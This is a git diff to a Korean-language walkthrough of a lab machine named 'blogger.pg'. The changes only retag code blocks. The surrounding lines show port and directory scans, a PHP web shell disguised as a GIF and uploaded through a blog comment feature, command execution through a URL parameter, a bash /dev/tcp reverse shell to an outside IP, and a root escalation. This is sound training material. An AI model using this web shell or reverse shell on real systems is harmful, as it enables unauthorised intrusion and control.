@@ -44,7 +44,7 @@ sudo nmap -p- target
 ```
 
 result
-```
+```text
 Nmap scan report for target (192.168.138.217)
 Host is up (0.099s latency).
 Not shown: 65512 closed tcp ports (reset)
@@ -82,7 +82,7 @@ gobuster dir -u http://target -w /usr/share/wordlists/dirb/common.txt -z
 ```
 
 result
-```
+```text
 ===============================================================
 Starting gobuster in directory enumeration mode
 ===============================================================
@@ -114,7 +114,7 @@ Finished
 ## Exploitation
 
 * 블로그 내의 댓글 기능에서 파일을 업로드할 수 있습니다.
-``` 
+```php
 GIF89a;
 <?php
 echo "<pre>";
@@ -124,7 +124,7 @@ echo "</pre>";
 ```
 * Burp를 통해 파일을 위 페이로드로 변조하여 업로드합니다.
 
-```
+```text
 http://blogger.pg/assets/fonts/blog/wp-content/uploads/2025/09/a.gif-1756801043.6129.php?cmd={command}
 ```
 * 위 url을 통해서 커맨드를 실행할 수 있습니다.
@@ -132,7 +132,7 @@ http://blogger.pg/assets/fonts/blog/wp-content/uploads/2025/09/a.gif-1756801043.
 ```shell
 nc -nvlp 4444
 ```
-```
+```bash
 http://blogger.pg/assets/fonts/blog/wp-content/uploads/2025/09/a.gif-1756801043.6129.php?cmd=bash%20-c%20%27bash%20-i%20>%26%20%2Fdev%2Ftcp%2F192.168.45.214%2F4444%200>%261%27
 
 # url encoded된 명령어의 원본
@@ -140,7 +140,7 @@ bash -c 'bash -i >& /dev/tcp/192.168.45.214/4444 0>&1'
 ```
 * netcat을 통해 reverse shell을 얻어냅니다.
 
-```
+```bash
 /usr/bin/script -qc /bin/bash /dev/null
 ```
 * reverse shell을 처음 얻어낸 상태에서는 shell세션이 없기 때문에 위 커맨드를 입력하여 새로운 bash 세션을 얻어냅니다.
@@ -163,6 +163,6 @@ sudo su
 
 ### etc
 linpeas
-```
+```text
 https://raw.githubusercontent.com/BRU1S3R/linpeas.sh/refs/heads/main/linpeas.sh
 ```
